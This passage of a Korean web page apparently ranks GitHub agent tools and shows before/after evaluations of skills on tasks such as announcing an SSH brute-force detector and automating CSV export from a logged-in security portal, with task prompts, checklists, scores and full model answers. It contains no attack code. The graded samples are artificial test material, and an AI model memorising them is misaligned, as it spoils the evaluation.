행동을 유도하는 형태가 된다.</span><b>과제</b><span>탐지 스크립트를 소개하는 150자 이내 공지문과 제목 3안을 쓴다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>150자 이내</li><li>5분·10회·JSON 출력 수치 포함</li><li>독자가 바로 할 행동 포함</li><li>서로 다른 제목 3안</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>내가 만든 SSH 무차별 대입 탐지 스크립트(detect_bruteforce.py: auth.log 에서 5분 내 실패 10회 이상 IP 를 찾아 JSON 으로 출력, 허용 IP 목록 지원, 설치 없이 python 만 있으면 실행)를 팀 사내 위키에 소개하는 150자 이내 한국어 공지문과 제목 3안을 써라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><p><strong>공지문 (약 130자)</strong>
+detect_bruteforce.py를 소개합니다. auth.log에서 5분 내 로그인 실패가 10회 이상인 IP를 찾아 JSON으로 출력합니다. 허용 IP 목록을 지원하며, 별도 설치 없이 Python만 있으면 바로 실행할 수 있습니다.</p>
+<p><strong>제목 3안</strong>
+1. SSH 무차별 대입 공격 탐지 스크립트 공유
+2. auth.log 분석으로 의심 IP를 찾는 detect_bruteforce.py
+3. 설치 없이 바로 쓰는 SSH 브루트포스 탐지 도구</p></div><div class='col'><h4>스킬 적용</h4><p><strong>진단: A (원고 없이 사실만 받음).</strong> 제공된 기능 사실만 사용했습니다.</p>
+<p><strong>공지문 (공백 포함 약 95자)</strong></p>
+<p>auth.log에서 5분 안에 로그인 실패가 10회 이상인 IP를 찾아 JSON으로 출력합니다. 허용 IP 목록을 지원하고, 설치 없이 python만 있으면 실행됩니다.</p>
+<p><strong>제목 3안</strong></p>
+<ol>
+<li>SSH 무차별 대입 탐지 스크립트 (detect_bruteforce.py)</li>
+<li>auth.log에서 SSH 무차별 대입 시도 IP 찾기</li>
+<li>5분 내 로그인 실패 10회 이상 IP 추출 스크립트</li>
+</ol>
+<p><strong>참고</strong>
+- 공지문에는 "빠르다", "정확하다" 같은 표현을 넣지 않았습니다. 근거 자료(처리 속도, 탐지 정확도 등)가 없어서입니다.
+- 실행 예시나 저장소 위치를 넣으려면 <code>[NEED: 저장소 링크 또는 실행 명령 예시]</code>를 알려주세요. 150자 안에서 한 줄 추가할 수 있습니다.</p></div></div></details><p class='src'><a href='https://github.com/coreyhaines31/marketingskills'>https://github.com/coreyhaines31/marketingskills</a></p></div></section><section class='detail' id='d7' role='dialog' aria-modal='true' aria-labelledby='h7'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>7위 · 앱 · JavaScript</div><h2 id='h7'>ego-lite<span class='own'>citrolabs</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>28.1k</b></span><span class='wk' title='이번 주 늘어난 스타'>+1.3k 이번 주</span></div></div><button class='pin' data-name='citrolabs/ego-lite' data-kw='[&quot;automation&quot;, &quot;browser&quot;, &quot;config&quot;, &quot;cost&quot;, &quot;disturbing&quot;, &quot;ego&quot;, &quot;fastest&quot;, &quot;lite&quot;, &quot;logged-in&quot;, &quot;sharing&quot;, &quot;state&quot;, &quot;zero&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>에이전트가 자기 Space(격리된 작업 공간)에서 브라우저 작업을 하는 동안 사용자는 자기 탭을 계속 쓸 수 있는 브라우저 앱이다. macOS 와 Windows 용이고 설치하면 모든 에이전트의 스킬 폴더에 ego-browser 스킬이 추가된다. 에이전트는 페이지를 구조화 텍스트(Snapshot)로 읽고 동작한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>에이전트 전용 Space 로 사용자 브라우저를 방해하지 않음</li><li>첫 실행 때 Chrome 로그인·쿠키·확장 이전 여부를 물음</li><li>npx skills add citrolabs/ego-lite 로 스킬만 설치 가능</li><li>에이전트에게 설치를 맡기는 방법도 안내</li><li>코드 기반 인터페이스로 복잡한 작업에서 토큰을 줄인다고 설명(README 벤치 31개 과제)</li><li>Linux 는 로드맵 단계</li></ul><div class='apply' data-name='citrolabs/ego-lite'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig down'><b>-1</b><span>나빠짐</span></div><div class='hl'>체크 4/4 → 3/4 (통과 수 줄음), 출력 토큰 3,709 → 2,883</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:100%'></i></span><b>4/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:75%'></i></span><b>3/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>표의 3개 열을 읽어 CSV 로 저장하는 단계가 순서대로 구체적이다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: fetch.py 코드가 헤더로 열 인덱스를 찾고 행을 모은 뒤 `os.replace(tmp, out)`로 저장한다. 스킬 적용: &quot;헤더에서 `경보 ID`, `심각도`, `시각` 열의 위치를 이름으로 찾아&quot;부터 임시 파일 저장, 검증, 보고까지 1~8단계로 적었다. 다만 실행 명령은 없다.</p></details></li><li><span>로그인 세션(이미 로그인된 브라우저 상태)을 어떻게 사용하는지와 사용자 브라우저를 방해하지 않는 방법을 설명한다</span><span class='dot y'>✓</span><span class='dot n'>✕</span><span class='chg down'>놓침</span><details><summary>근거</summary><p>스킬 없이: `storage_state=STATE`로 세션을 재사용하고 `headless=True`의 별도 Chromium 컨텍스트에서 돌려 사용자 브라우저와 분리한다. 스킬 적용: &quot;로그인해 둔 브라우저 컨텍스트를 에이전트가 이어 쓰도록&quot;이라며 세션 재사용만 설명한다. 사용자 브라우저와 분리하거나 방해를 피하는 방법은 없고, 오히려 &quot;브라우저 프로필이 있는 사용자 계정으로 실행해야&quot; 한다고 한다.</p></details></li><li><span>자격증명을 파일·프롬프트에 직접 넣지 않는 등 보안상 주의점을 명시한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;비밀번호를 스크립트에 넣지 않고&quot;, &quot;`chmod 600`… 세션 = 자격증명이므로 git·공유폴더 금지&quot;. 스킬 적용: &quot;비밀번호, OTP 시드, 토큰을 스크립트나 프롬프트에 넣지 않습니다.&quot;</p></details></li><li><span>실패 시 점검 항목(페이지 구조 변경, 세션 만료 등)이 2개 이상이다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 종료 코드별 표에 SESSION_EXPIRED, TABLE_NOT_FOUND(&quot;화면 개편&quot;), HEADER_MISMATCH, VPN 끊김 등이 있다. 스킬 적용: 점검 표에 &quot;세션 만료&quot;, &quot;페이지 구조 변경&quot;, &quot;헤더 이름이 바뀌었는지&quot;, 행 0개, 페이지네이션 등이 있다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>통과 수가 줄어 이 과제에서는 개선 근거 없음</div><div><b>출력 길이 (비용 참고)</b>3,709 → 2,883 토큰 (-22%)</div><div><b>한계</b>스킬은 ego-browser 명령을 먼저 확인하라고 하는데 실행 환경이 없어 명령 문법을 쓰지 못함. 실제 앱 동작은 재지 못함. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>브라우저 자동화 지침이 있으면 로그인된 사내 포털의 반복 수집을 사용자 브라우저를 방해하지 않는 재현 가능한 단계로 더 구체적으로 계획한다.</span><b>과제</b><span>로그인이 필요한 보안 포털의 신규 경보 표 3개 열을 매일 CSV 로 저장하는 자동화 절차를 제시한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>표를 읽어 CSV 로 저장하는 단계</li><li>로그인 세션 사용과 사용자 브라우저 비방해</li><li>자격증명 보안 주의</li><li>실패 시 점검 항목 2개 이상</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>매일 아침 로그인이 필요한 사내 보안 포털(https://portal.example.internal/alerts)에서 &#x27;신규 경보&#x27; 표를 열어 경보 ID·심각도·시각 3개 열을 복사해 alerts_YYYYMMDD.csv 로 저장하는 일을 손으로 하고 있다. 이를 AI 에이전트의 브라우저 자동화로 바꾸려 한다. 실행 절차(명령 또는 단계), 로그인 상태를 어떻게 다루는지, 실패 시 점검할 것을 구체적으로 제시하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>신규 경보 CSV 자동 저장 설계</h1>
+<h2>0. 구조 권고</h2>
+<ul>
+<li>AI 에이전트는 <strong>최초 1회 셀렉터 탐색과 스크립트 작성</strong>에만 쓰세요.</li>
+<li>매일 아침 실행은 <strong>고정된 Playwright 스크립트</strong>가 맡게 하세요. 결과가 결정적이고, 비용이 들지 않으며, 경보 데이터가 외부 LLM으로 나가지 않습니다.</li>
+<li>포털에 CSV 내보내기나 API가 있으면 브라우저 자동화보다 그쪽이 더 안정적입니다. 먼저 확인해 보세요.</li>
+<li>보안 포털이므로 자동화 허용 여부와 전용 계정(읽기 전용) 발급을 보안팀에 확인하세요.</li>
+</ul>
+<h2>1. 준비 (1회)</h2>
+<pre><code class="language-bash">python -m venv /opt/alert-job/venv
+/opt/alert-job/venv/bin/pip install playwright
+/opt/alert-job/venv/bin/playwright install chromium
+mkdir -p /data/alerts &amp;&amp; chmod 700 /opt/alert-job
+</code></pre>
+<h2>2. 로그인 상태 처리</h2>
+<p>비밀번호를 스크립트에 넣지 않고, <strong>로그인된 세션(storageState)을 파일로 저장해 재사용</strong>합니다.</p>
+<p><code>login_once.py</code> (사람이 한 번만 실행, SSO/MFA도 직접 통과):</p>
+<pre><code class="language-python">from playwright.sync_api import sync_playwright
+with sync_playwright() as p:
+    b = p.chromium.launch(headless=False)
+    ctx = b.new_context()
+    page = ctx.new_page()
+    page.goto(&quot;https://portal.example.internal/alerts&quot;)
+    input(&quot;로그인 완료 후 경보 화면이 보이면 Enter: &quot;)
+    ctx.storage_state(path=&quot;/opt/alert-job/state.json&quot;)
+    b.close()
+</code></pre>
+<pre><code class="language-bash">chmod 600 /opt/alert-job/state.json   # 세션 = 자격증명이므로 git·공유폴더 금지
+</code></pre>
+<ul>
+<li>세션이 만료되면 스크립트는 <strong>자동 재로그인을 시도하지 않고 종료 코드 2로 실패하며 알림</strong>을 보냅니다. 그러면 사람이 <code>login_once.py</code>를 다시 실행합니다.</li>
+<li>만료 주기가 짧아 매일 깨진다면, 보안팀과 협의해 서비스 계정(TOTP 또는 인증서 기반)을 쓰는 방식으로 전환하세요.</li>
+</ul>
+<h2>3. 실행 스크립트 <code>fetch.py</code></h2>
+<p>아래 셀렉터와 열 이름은 가정입니다. 실제 DOM에 맞게 고치세요.</p>
+<pre><code class="language-python">import csv, sys, os, datetime, pathlib
+from playwright.sync_api import sync_playwright, TimeoutError as PWTimeout
+
+URL   = &quot;https://portal.example.internal/alerts&quot;
+STATE = &quot;/opt/alert-job/state.json&quot;
+OUTDIR = pathlib.Path(&quot;/data/alerts&quot;)
+WANT  = [&quot;경보 ID&quot;, &quot;심각도&quot;, &quot;시각&quot;]
+
+def main():
+    out = OUTDIR / f&quot;alerts_{datetime.date.today():%Y%m%d}.csv&quot;
+    with sync_playwright() as p:
+        b = p.chromium.launch(headless=True)
+        ctx = b.new_context(storage_state=STATE)
+        page = ctx.new_page()
+        page.goto(URL, wait_until=&quot;networkidle&quot;, timeout=60000)
+
+        # 세션 만료 감지
+        if &quot;login&quot; in page.url.lower() or page.locator(&quot;input[type=password]&quot;).count():
+            print(&quot;SESSION_EXPIRED&quot;); sys.exit(2)
+
+        # '신규 경보' 표 찾기 (섹션 제목 기준)
+        section = page.locator(&quot;section:has(h2:has-text('신규 경보'))&quot;)
+        try:
+            section.locator(&quot;table&quot;).wait_for(timeout=30000)
+        except PWTimeout:
+            print(&quot;TABLE_NOT_FOUND&quot;); sys.exit(3)
+
+        table = section.locator(&quot;table&quot;)
+        headers = [h.strip() for h in table.locator(&quot;thead th&quot;).all_inner_texts()]
+        try:
+            idx = [headers.index(w) for w in WANT]
+        except ValueError:
+            print(f&quot;HEADER_MISMATCH {headers}&quot;); sys.exit(4)
+
+        rows = []
+        while True:
+            for tr in table.locator(&quot;tbody tr&quot;).all():
+                cells = [c.strip() for c in tr.locator(&quot;td&quot;).all_inner_texts()]
+                if len(cells) &gt; max(idx):
+                    rows.append([cells[i] for i in idx])
+            nxt = section.locator(&quot;button:has-text('다음'):not([disabled])&quot;)  # 페이지네이션
+            if nxt.count() == 0: break
+            nxt.click(); page.wait_for_load_state(&quot;networkidle&quot;)
+
+        # 빈 표가 정상인지 확인
+        if not rows and section.locator(&quot;text=경보가 없습니다&quot;).count() == 0:
+            print(&quot;EMPTY_UNEXPECTED&quot;); sys.exit(5)
+
+        tmp = out.with_suffix(&quot;.tmp&quot;)
+        with open(tmp, &quot;w&quot;, newline=&quot;&quot;, encoding=&quot;utf-8-sig&quot;) as f:  # 엑셀 한글 호환
+            w = csv.writer(f); w.writerow(WANT); w.writerows(rows)
+        os.replace(tmp, out)                                         # 원자적 저장
+        print(f&quot;OK {len(rows)} rows -&gt; {out}&quot;)
+        b.close()
+
+main()
+</code></pre>
+<h2>4. 스케줄링</h2>
+<p>cron (평일 07:30):</p>
+<pre><code>30 7 * * 1-5 /opt/alert-job/venv/bin/python /opt/alert-job/fetch.py &gt;&gt; /opt/alert-job/run.log 2&gt;&amp;1 || /opt/alert-job/notify.sh $?
+</code></pre>
+<p>Windows는 작업 스케줄러에서 같은 명령을 등록하세요. 실행 머신은 사내망/VPN에 접속되어 있어야 합니다. <code>notify.sh</code>는 메일이나 메신저로 종료 코드를 보내는 스크립트입니다.</p>
+<h2>5. 실패 시 점검 목록</h2>
+<table>
+<thead>
+<tr>
+<th>종료 코드/증상</th>
+<th>원인</th>
+<th>조치</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>2 SESSION_EXPIRED</td>
+<td>세션 만료, 계정 잠김, 비밀번호 변경</td>
+<td><code>login_once.py</code> 재실행, 계정 상태 확인</td>
+</tr>
+<tr>
+<td>3 TABLE_NOT_FOUND</td>
+<td>화면 개편, 로딩 지연, 섹션명 변경</td>
+<td>헤드풀로 실행해 DOM 확인, 셀렉터 수정, 타임아웃 조정</td>
+</tr>
+<tr>
+<td>4 HEADER_MISMATCH</td>
+<td>열 이름·순서 변경</td>
+<td>로그에 찍힌 헤더 확인 후 <code>WANT</code> 수정</td>
+</tr>
+<tr>
+<td>5 EMPTY_UNEXPECTED</td>
+<td>로딩 실패를 빈 표로 오인, 권한 문제</td>
+<td>수동으로 화면 확인, 계정 권한 점검</td>
+</tr>
+<tr>
+<td>타임아웃/접속 불가</td>
+<td>VPN 끊김, DNS, 인증서, 프록시</td>
+<td>실행 머신에서 <code>curl -I https://portal.example.internal</code> 확인</td>
+</tr>
+<tr>
+<td>파일 없음/0건</td>
+<td>디스크 권한, 경로, 스케줄러 미실행</td>
+<td><code>run.log</code>, cron 상태, <code>/data/alerts</code> 쓰기 권한 확인</td>
+</tr>
+<tr>
+<td>값이 깨짐</td>
+<td>인코딩 문제</td>
+<td><code>utf-8-sig</code> 유지, 엑셀이 아닌 도구라면 <code>utf-8</code></td>
+</tr>
+</tbody>
+</table>
+<p>디버깅을 쉽게 하려면 실패 시 <code>page.screenshot(path=...)</code>와 <code>context.tracing</code>을 켜서 남기세요. 추가로 다음을 권장합니다.
+- 어제 대비 행 수가 급감하면 경고를 보내는 검증
+- 로그 7~30일 보관
+- 포털 업데이트 후 첫 실행은 직접 확인</p>
+<h2>6. 보안 유의사항</h2>
+<ul>
+<li><code>state.json</code>은 600 권한으로 두고, 읽기 전용 계정의 세션만 저장하세요.</li>
+<li>CSV 저장 경로의 접근 권한을 포털 경보 열람 권한과 동일 수준으로 맞추세요.</li>
+<li>로그에 경보 내용이 남지 않게 하세요. 행 수와 상태만 기록하면 됩니다.</li>
+</ul></div><div class='col'><h4>스킬 적용</h4><p>먼저 한 가지 밝혀 둡니다. 스킬 지침상 브라우저 작업 전에 <code>ego-browser skill</code>을 실행해 설치된 버전의 안내를 따라야 하는데, 이 답변을 쓰는 지금은 실행하지 못했습니다. 그래서 ego-browser의 구체적인 명령 문법은 지어내지 않고 단계 단위로 적었습니다. 실제 구현 전에 <code>ego-browser skill</code> 출력으로 명령을 확정하세요.</p>
+<h2>1. 실행 절차</h2>
+<ol>
+<li><strong>준비 (1회)</strong></li>
+<li><code>ego-browser skill</code>을 실행해 현재 버전의 사용법을 확인합니다.</li>
+<li><code>ego-browser</code>를 찾을 수 없으면 설치 안내(macOS 또는 Windows)를 따릅니다.</li>
+<li>
+<p>ego-browser 창에서 사람이 직접 포털에 로그인해 세션을 만듭니다.</p>
+</li>
+<li>
+<p><strong>매일 실행 (에이전트)</strong></p>
+</li>
+<li><code>https://portal.example.internal/alerts</code>를 엽니다.</li>
+<li>로그인 상태를 확인합니다. 로그인 페이지로 리다이렉트되었거나 표가 없으면 3번 항목(로그인 처리)으로 갑니다.</li>
+<li>'신규 경보' 표가 완전히 로드될 때까지 기다립니다. 고정 대기 시간보다 표 요소와 행 출현을 기다리는 방식이 안전합니다.</li>
+<li>표 헤더에서 <code>경보 ID</code>, <code>심각도</code>, <code>시각</code> 열의 위치를 이름으로 찾아 해당 3개 열만 추출합니다. 열 순서에 의존하지 않아야 합니다.</li>
+<li>페이지네이션이나 "더 보기"가 있으면 끝까지 넘기며 모든 행을 모읍니다.</li>
+<li>추출한 데이터를 CSV로 저장합니다.<ul>
+<li>파일명은 <code>alerts_$(date +%Y%m%d).csv</code>입니다.</li>
+<li>헤더 행을 포함하고, UTF-8(BOM 포함 권장, 엑셀에서 한글이 깨지지 않도록)로 저장하며, 쉼표나 따옴표가 있는 필드는 따옴표로 감쌉니다.</li>
+<li>임시 파일에 쓴 뒤 이름을 바꿔 저장하면 반쯤 쓰인 파일이 남지 않습니다.</li>
+</ul>
+</li>
+<li>검증합니다. 행 수가 화면에 표시된 건수와 일치하는지, 3개 열에 빈 값이 없는지 확인합니다.</li>
+<li>
+<p>결과(저장 경로, 행 수)만 한 줄로 보고합니다.</p>
+</li>
+<li>
+<p><strong>스케줄링</strong>: cron, launchd, 작업 스케줄러 등으로 매일 아침 에이전트를 호출합니다. 브라우저 프로필이 있는 사용자 계정으로 실행해야 로그인 세션을 쓸 수 있습니다.</p>
+</li>
+</ol>
+<h2>2. 로그인 상태 처리</h2>
+<ul>
+<li>ego-browser는 사용자가 로그인해 둔 브라우저 컨텍스트를 에이전트가 이어 쓰도록 설계되어 있으므로, 평소에는 세션을 재사용합니다.</li>
+<li>비밀번호, OTP 시드, 토큰을 스크립트나 프롬프트에 넣지 않습니다.</li>
+<li>세션이 만료되면 에이전트가 우회하거나 자격 증명을 추측하지 않고 즉시 중단합니다. "로그인 필요"라고 알리고, 사용자가 브라우저에서 직접 SSO/MFA를 통과한 뒤 재실행하게 합니다.</li>
+<li>세션 유지 기간은 포털 정책에 달려 있습니다. 며칠마다 만료된다면 그 주기에 맞춘 재로그인 절차를 운영 규칙에 넣으세요.</li>
+<li>쿠키나 스토리지를 지우기 전에는 <code>references/clearing-state.md</code>를 읽어야 합니다. 일부 삭제는 프로필 전체에 영향을 주어 로그인이 모두 풀릴 수 있습니다.</li>
+</ul>
+<h2>3. 실패 시 점검 목록</h2>
+<table>
+<thead>
+<tr>
+<th>증상</th>
+<th>점검</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>로그인 페이지가 열림</td>
+<td>세션 만료입니다. 수동 재로그인 후 재실행합니다. VPN이나 사내망 연결도 확인합니다.</td>
+</tr>
+<tr>
+<td>표를 못 찾음</td>
+<td>로딩 지연, iframe/Shadow DOM, 페이지 구조 변경을 확인합니다. 실패 시점의 스크린샷을 남겨 두세요.</td>
+</tr>
+<tr>
+<td>열이 없거나 값이 어긋남</td>
+<td>헤더 이름이 바뀌었는지, 열이 추가·재배치되었는지 확인합니다. 이름 기반 매칭이므로 헤더 불일치는 오류로 중단합니다.</td>
+</tr>
+<tr>
+<td>행이 0개</td>
+<td>경보가 실제로 없는 것인지 로딩 실패인지 구분합니다. 화면의 "데이터 없음" 문구가 보이면 정상, 아니면 실패로 처리합니다.</td>
+</tr>
+<tr>
+<td>행이 일부만 저장됨</td>
+<td>페이지네이션, 무한 스크롤, 필터(기간·상태) 기본값을 확인합니다.</td>
+</tr>
+<tr>
+<td>시각이 어긋남</td>
+<td>포털 표시 시간대와 원본 형식(예: <code>2025-01-01 09:00 KST</code>)을 확인하고 그대로 보존합니다.</td>
+</tr>
+<tr>
+<td>한글이 깨짐</td>
+<td>인코딩(UTF-8 BOM)을 확인합니다.</td>
+</tr>
+<tr>
+<td>파일 덮어쓰기·중복</td>
+<td>같은 날 재실행 시 정책(덮어쓰기 또는 <code>_2</code> 접미사)을 정해 둡니다.</td>
+</tr>
+<tr>
+<td>스케줄 실행만 실패</td>
+<td>스케줄러 계정이 브라우저 프로필 소유 계정과 같은지, 화면 잠금이나 절전 상태가 아닌지 확인합니다.</td>
+</tr>
+<tr>
+<td>명령을 모름</td>
+<td><code>ego-browser skill</code>을 다시 실행합니다. 업그레이드 후나 대화 요약 후에도 다시 실행합니다.</td>
+</tr>
+</tbody>
+</table>
+<p>실패 시에는 파일을 만들지 않거나 <code>.failed</code>로 구분하고, 원인(로그인 필요, 표 없음, 헤더 불일치 등)과 스크린샷 경로를 알림으로 남기게 하세요. 그래야 "조용히 빈 CSV가 쌓이는" 일을 막을 수 있습니다.</p>
+<p>원하시면 <code>ego-browser skill</code> 출력을 확인한 뒤 실제 명령으로 구체화한 스크립트를 작성해 드리겠습니다.</p></div></div></details><p class='src'><a href='https://github.com/citrolabs/ego-lite'>https://github.com/citrolabs/ego-lite</a></p></div></section><section class='detail' id='d8' role='dialog' aria-modal='true' aria-labelledby='h8'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>8위 · 앱 · TypeScript</div><h2 id='h8'>orca<span class='own'>stablyai</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>187k</b></span><span class='wk' title='이번 주 늘어난 스타'>+19.9k 이번 주</span></div></div><button class='pin' data-name='stablyai/orca' data-kw='[&quot;agy&quot;, &quot;available&quot;, &quot;bots&quot;, &quot;desktop&quot;, &quot;e.g&quot;, &quot;fleet&quot;, &quot;grok&quot;, &quot;mobile&quot;, &quot;orca&quot;, &quot;remote&quot;, &quot;runtime&quot;, &quot;subscription&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>자신의 Claude Code 나 Codex 구독을 그대로 쓰는 데스크톱 앱이다. 큰 작업을 한 에이전트가 쪼개 워커 에이전트들에게 맡기게 할 수 있고, SSH 호스트나 원격 서버에서 실행하며 모바일 앱으로 알림을 받는다. macOS, Windows, Linux 를 지원한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>Slack·Linear·GitHub 에서 요청하면 봇이 PR 까지 작업</li><li>에이전트를 채팅 UI 와 원시 CLI 로 오가며 사용</li><li>코디네이터가 워커 에이전트를 별도 워크스페이스에서 실행</li><li>SSH 호스트와 원격 Orca 서버에서 실행</li><li>iOS·Android 앱으로 에이전트 호출 알림과 답장</li><li>AI 변경분의 줄 단위 리뷰 노트를 에이전트에 전달</li></ul><div class='apply' data-name='stablyai/orca'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>체크 4/4 → 4/4 (통과 수 같음), 출력 토큰 4,570 → 4,958</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:100%'></i></span><b>4/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:100%'></i></span><b>4/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>5개 조각 중 병렬 가능한 것과 순서 의존이 있는 것을 구분해 이유와 함께 명시한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;계약을 먼저 고정한 뒤 병렬로 진행한다&quot;, Phase 0 직렬 → Phase 1 병렬 → Phase 2 통합 직렬. 스킬 적용: &quot;W2는 LoginEvent 객체를 직접 만들어 테스트하므로 W1을 기다리지 않습니다&quot;, P0 선행 후 5개 병렬, 이후 순차 통합.</p></details></li><li><span>각 워커에게 넘길 입력(인터페이스·파일 경로·완료 조건)이 구체적이다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 워커 표에 소유 파일·입력·완료 기준이 있고 &quot;pytest tests/test_&lt;모듈&gt;.py&quot;를 지정. 스킬 적용: &quot;수정 가능 파일&quot;, &quot;계약: models.py와 CONTRACT.md 경로&quot;, &quot;수락 기준: pytest tests/test_detector.py -q 통과, ruff check 오류 없음&quot;.</p></details></li><li><span>워커들이 같은 파일을 동시에 건드리지 않게 분리하는 방법(작업 공간·파일 소유)이 있다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;워커마다 소유 파일을 분리한다&quot;, &quot;각 워커는 독립 브랜치/worktree&quot;. 스킬 적용: &quot;각 워커는 자기 파일만 수정&quot;, &quot;별도 worktree와 브랜치&quot;, 공유 파일은 코디네이터만 수정.</p></details></li><li><span>결과를 모아 검증하는 절차(통합 테스트 실행 등)가 있다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;전체 pytest를 직접 실행한다&quot;, e2e 테스트 추가, &quot;git diff --stat으로 확인&quot;. 스킬 적용: &quot;머지 후 매번 pytest를 직접 돌립니다&quot;, &quot;xfail을 해제하고 e2e를 실행&quot;.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>이 과제에서는 차이 없음</div><div><b>출력 길이 (비용 참고)</b>4,570 → 4,958 토큰 (+8%)</div><div><b>한계</b>스킬 없이도 계약 선행·파일 소유 분리 같은 계획이 나옴. Orca 앱의 실제 오케스트레이션은 재지 못함. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>오케스트레이션 지침이 있으면 큰 탐지 도구 작업을 독립된 하위 작업과 완료 기준으로 쪼개 워커에게 맡기는 계획이 더 명확해진다.</span><b>과제</b><span>파서·탐지 규칙·허용 IP·JSON 출력·테스트 5개 조각을 코디네이터와 워커로 나누는 계획을 세운다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>병렬·순차 구분과 이유</li><li>워커별 입력과 완료 조건</li><li>같은 파일 동시 수정 방지</li><li>결과 통합 검증 절차</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>보안 로그 탐지 도구를 만든다: (a) auth.log 파서, (b) sliding window 탐지 규칙, (c) 허용 IP 목록 처리, (d) JSON 결과 출력, (e) pytest 테스트. 한 에이전트가 코디네이터가 되어 워커 에이전트들에게 나눠 맡기려 한다. 어떻게 쪼개고, 무엇을 병렬로 하고 무엇을 순서대로 하며, 각 워커에 무엇을 넘기고 결과를 어떻게 모을지 구체적으로 계획하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>코디네이터 계획</h1>
+<h2>원칙</h2>
+<ul>
+<li><strong>계약을 먼저 고정한 뒤 병렬로 진행한다.</strong> 병렬 작업이 깨지는 주된 원인은 인터페이스 불일치다.</li>
+<li><strong>워커마다 소유 파일을 분리한다.</strong> 서로의 파일은 수정하지 못하고, 계약 변경은 코디네이터에게만 요청한다.</li>
+<li>테스트는 구현 워커와 <strong>다른 워커</strong>가 계약만 보고 작성한다. 그래야 구현자의 오해가 테스트에 그대로 복제되지 않는다.</li>
+<li>워커의 "완료" 보고는 믿지 않고 코디네이터가 직접 pytest를 돌려 확인한다.</li>
+</ul>
+<h2>단계별 흐름</h2>
+<pre><code>Phase 0 (직렬, 코디네이터)  계약 + 픽스처 확정
+        │
+Phase 1 (병렬)  ┌ W-A 파서
+                ├ W-B 탐지기
+                ├ W-C 허용목록 + JSON 출력
+                └ W-D 테스트
+        │
